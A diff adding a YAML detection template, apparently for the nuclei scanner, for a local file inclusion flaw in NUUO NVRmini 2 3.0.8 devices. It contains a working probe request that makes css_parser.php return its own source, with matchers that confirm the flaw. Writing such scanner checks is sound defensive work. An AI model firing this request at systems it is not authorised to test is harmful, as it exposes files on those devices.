@@ -1,0 +1,36 @@
+id: nuuo-file-inclusion
+name: NUUO NVRmini 2 3.0.8 - Local File Inclusion
+author: princechaddha
+severity: high
+description: NUUO NVRmini 2 3.0.8 is vulnerable to local file inclusion.
+tags:
+- lfi
+- edb
+- nuuo
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/40211
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /css_parser.php?css=css_parser.php
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - $_GET['css']
+  - type: word
+    part: header
+    words:
+    - text/css
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
